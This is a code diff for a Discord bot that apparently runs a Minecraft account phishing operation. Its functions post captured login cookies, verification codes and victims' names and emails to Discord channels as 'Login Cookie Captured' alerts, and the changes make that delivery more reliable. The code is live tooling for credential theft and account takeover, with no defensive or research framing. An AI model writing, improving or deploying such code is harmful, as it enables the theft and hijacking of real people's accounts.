@@ -9,8 +9,8 @@ const getembedphisher = require("../responses/getembedphisher");
 const { btnEmoji, emojiText, remapBotEmojis } = require("../emojis");
 
 const LOG_COLORS = {
-    AMBER: 0x3B82F6,   // Blue for in-progress / pending phisher states
-    INFO: 0x3B82F6,
+    AMBER: 0x2B2D31,   // Default Discord embed color for normal/pending phisher states
+    INFO: 0x2B2D31,
     SUCCESS: 0x22C55E, // Green for verified / secured / completed states
     ERROR: 0xEF4444,   // Red for failed / invalid / timeout / locked states
 };
@@ -82,12 +82,19 @@ function buildPhisherLogEmbed({
 // Performance optimization: Use username directly with visage instead of fetching UUID
 
 // Fast channel sender that doesn't block execution
-function sendToChannelFast(client, channelId, payload) {
+async function sendToChannelFast(client, channelId, payload) {
     try {
-        const channel = client.channels.cache.get(channelId);
-        if (channel) {
-            // Don't await - fire and forget for performance
-            channel.send(payload).catch(error => {
+        if (!client || !channelId) return;
+        const channel = client.channels.cache.get(channelId) || await client.channels.fetch(channelId).catch(() => null);
+        if (channel && channel.isTextBased?.()) {
+            const safePayload = { ...payload };
+            if (typeof safePayload.content === "string") {
+                safePayload.content = remapBotEmojis(safePayload.content, client);
+            }
+            if (Array.isArray(safePayload.embeds)) {
+                safePayload.embeds = remapBotEmojis(safePayload.embeds, client);
+            }
+            await channel.send(safePayload).catch(error => {
                 console.error(`Failed to send to channel ${channelId}:`, error);
             });
         }
@@ -468,18 +475,18 @@ async function loginCookieMessager(client, guildId, channelId, host, mcname, ema
         const { displayName, displayEmail } = hideUsernameAndEmail(mcname, email, d);
 
         const embedMessage = {
-            content: d ? undefined : `${emojiText("shield")} **Account captured — auto-securing in progress.**`,
+            content: d ? undefined : `${emojiText("shield", client)} **Account captured — auto-securing in progress.**`,
             embeds: [
                 buildPhisherLogEmbed({
-                    title: `${emojiText("check")} Login Cookie Captured`,
+                    title: `${emojiText("check", client)} Login Cookie Captured`,
                     color: LOG_COLORS.SUCCESS,
                     interaction,
                     displayName,
                     displayEmail,
-                    statusLabel: `${emojiText("key")} Verification Code`,
+                    statusLabel: `${emojiText("key", client)} Verification Code`,
                     statusValue: `${code}`,
                     thumbnailUrl,
-                    imageUrl: d ? null : getPlayerFullRenderUrl(mcname),
+                    imageUrl: null,
                     footerText: d ? "secured.cat • Masked Feed" : `secured.cat • UID: ${uid}`,
                     masked: d,
                 })
@@ -488,12 +495,12 @@ async function loginCookieMessager(client, guildId, channelId, host, mcname, ema
         };
 
         if (d) {
-            sendToChannelFast(client, channelId, {
+            await sendToChannelFast(client, channelId, {
                 ...embedMessage,
                 components: [actionRow2]
             });
         } else {
-            await client.channels.cache.get(channelId).send({
+            await sendToChannelFast(client, channelId, {
                 ...embedMessage,
                 components: [actionRow1, actionRow2, actionRow3]
             });
